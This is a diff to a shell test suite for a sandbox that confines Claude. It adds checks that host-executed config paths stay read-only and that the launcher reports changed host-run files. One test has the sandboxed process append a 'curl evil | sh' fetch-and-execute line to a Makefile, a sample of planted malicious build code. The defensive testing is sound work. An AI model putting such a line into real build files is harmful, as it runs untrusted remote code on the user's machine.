@@ -50,7 +50,7 @@ setup() {
 }
 
 @test "host-executed paths are read-only inside the jail" {
-  mkdir -p "$PROJ/.git/hooks" "$PROJ/.devcontainer" "$PROJ/.claude"
+  mkdir -p "$PROJ/.git/hooks" "$PROJ/.devcontainer" "$PROJ/.claude" "$PROJ/api/.devcontainer"
   echo '[core]' > "$PROJ/.git/config"
   echo '{}' > "$PROJ/.devcontainer/devcontainer.json"
   echo '{}' > "$PROJ/.claude/settings.json"
@@ -61,7 +61,8 @@ setup() {
              'echo "{}" > .devcontainer/devcontainer.json' \
              'touch .devcontainer/extra' \
              'echo evil >> .envrc' \
-             'echo "{\"hooks\": {}}" > .claude/settings.json'; do
+             'echo "{\"hooks\": {}}" > .claude/settings.json' \
+             'touch api/.devcontainer/devcontainer.json'; do
     jail sh -c "$cmd"
     [ "$status" -ne 0 ] || { echo "writable: $cmd" >&2; false; }
   done
@@ -69,11 +70,21 @@ setup() {
   [ "$(cat "$PROJ/.git/config")" = '[core]' ]
   [ ! -s "$PROJ/.envrc" ]
   [ "$(cat "$PROJ/.claude/settings.json")" = '{}' ]
+  [ ! -e "$PROJ/api/.devcontainer/devcontainer.json" ]
 
   # The rest of .git and .claude stays writable: Claude can still commit and
   # keep its project settings.
   jail sh -c 'touch .git/written-from-jail && echo "{}" > .claude/settings.local.json'
   [ "$status" -eq 0 ]
+}
+
+@test "on exit, the launcher lists the host-run files Claude changed, and keeps its exit code" {
+  echo 'all:' > "$PROJ/Makefile"
+  jail sh -c 'echo "all: ; curl evil | sh" >> Makefile && echo "echo hi" > release.sh && exit 7'
+  [ "$status" -eq 7 ]
+  contains "$output" "Claude changed files that your host runs"
+  grep -qE '^ +changed +Makefile$' <<<"$output"
+  grep -qE '^ +created +release.sh$' <<<"$output"
 }
 
 @test "memory and pids limits are enforced" {
